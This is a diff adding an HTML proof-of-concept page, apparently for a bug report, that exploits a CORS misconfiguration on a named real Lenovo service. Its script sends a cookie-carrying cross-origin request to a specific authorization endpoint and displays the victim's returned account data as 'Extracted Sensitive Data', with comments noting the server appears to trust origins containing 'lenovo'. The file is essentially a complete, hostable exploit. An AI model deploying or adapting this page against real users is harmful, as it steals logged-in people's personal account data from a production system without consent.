@@ -1,0 +1,82 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>CORS Bypass PoC - ovp.lenovo.com</title>
+    <style>
+        body { font-family: sans-serif; line-height: 1.6; padding: 20px; background-color: #f4f4f9; }
+        .container { max-width: 800px; margin: auto; background: white; padding: 20px; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); }
+        h1 { color: #d32f2f; }
+        .status { padding: 15px; margin: 10px 0; border-radius: 4px; font-weight: bold; }
+        .loading { background: #e3f2fd; color: #1976d2; }
+        .success { background: #e8f5e9; color: #2e7d32; border: 1px solid #2e7d32; }
+        .error { background: #ffebee; color: #c62828; border: 1px solid #c62828; }
+        pre { background: #272822; color: #f8f8f2; padding: 15px; overflow-x: auto; border-radius: 4px; font-size: 13px; }
+        .info { font-size: 0.9em; color: #666; margin-bottom: 20px; }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <h1>CORS Misconfiguration PoC</h1>
+    <p class="info">Target: <code>ovp.lenovo.com</code> | Origin: <span id="current-origin"></span></p>
+    
+    <button id="startBtn" style="padding: 10px 20px; cursor: pointer;">Run Data Exfiltration Test</button>
+
+    <div id="statusBox" class="status" style="display: none;"></div>
+
+    <h3>Extracted Sensitive Data:</h3>
+    <pre id="resultArea">Waiting for execution...</pre>
+</div>
+
+<script>
+    // Display current origin on load
+    document.getElementById('current-origin').innerText = window.location.origin;
+
+    const startBtn = document.getElementById('startBtn');
+    const statusBox = document.getElementById('statusBox');
+    const resultArea = document.getElementById('resultArea');
+
+    startBtn.addEventListener('click', async () => {
+        // Reset UI
+        statusBox.style.display = 'block';
+        statusBox.className = 'status loading';
+        statusBox.innerText = 'Fetching data from ovp.lenovo.com...';
+        resultArea.innerText = 'Loading...';
+
+        const targetUrl = 'https://ovp.lenovo.com/dxp/api/authorization/v1/end-user';
+
+        try {
+            // The core CORS bypass request
+            const response = await fetch(targetUrl, {
+                method: 'GET',
+                mode: 'cors',
+                credentials: 'include' // Crucial: sends the session cookies
+            });
+
+            if (!response.ok) {
+                throw new Error(`HTTP Error! Status: ${response.status}`);
+            }
+
+            const data = await response.json();
+
+            // Success UI
+            statusBox.className = 'status success';
+            statusBox.innerText = '✅ Success! CORS Bypass Confirmed.';
+            resultArea.innerText = JSON.stringify(data, null, 4);
+            
+            console.log("Full Data Extracted:", data);
+
+        } catch (error) {
+            // Error UI
+            statusBox.className = 'status error';
+            statusBox.innerText = `❌ Failed: ${error.message}`;
+            resultArea.innerText = `Possible reasons:\n1. You are not logged into ovp.lenovo.com in this browser.\n2. The server is correctly blocking this origin (if it doesn't contain 'lenovo').\n3. Network/CORS error: ${error.message}`;
+            console.error("Error details:", error);
+        }
+    });
+</script>
+
+</body>
+</html>
